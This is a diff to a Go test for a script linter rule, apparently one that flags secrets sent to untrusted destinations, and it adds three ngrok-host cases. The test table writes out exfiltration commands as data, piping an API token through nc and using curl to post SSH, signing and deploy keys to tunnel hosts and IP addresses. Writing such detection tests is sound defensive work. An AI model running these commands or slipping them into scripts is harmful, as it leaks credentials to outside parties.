@@ -37,6 +37,9 @@ func TestGL097_ExfilToUntrustedDestIsError(t *testing.T) {
 		`echo "$API_TOKEN" | nc 198.51.100.7 4444`:                              "198.51.100.7",
 		`curl --url=https://203.0.113.8/i -d "s=$SSH_KEY"`:                      "203.0.113.8",
 		`curl -d "k=$SIGNING_KEY" https://3f9a2c.lhr.life/c`:                    "3f9a2c.lhr.life",
+		`curl -d "t=$DEPLOY_TOKEN" https://abc-def.ngrok-free.dev/x`:            "abc-def.ngrok-free.dev",
+		`curl -d "t=$DEPLOY_TOKEN" https://x.ngrok.app/h`:                       "x.ngrok.app",
+		`curl -d "t=$DEPLOY_TOKEN" https://x.ngrok.dev/h`:                       "x.ngrok.dev",
 	}
 	for line, dest := range cases {
 		fs := findings097(t, script097(line))
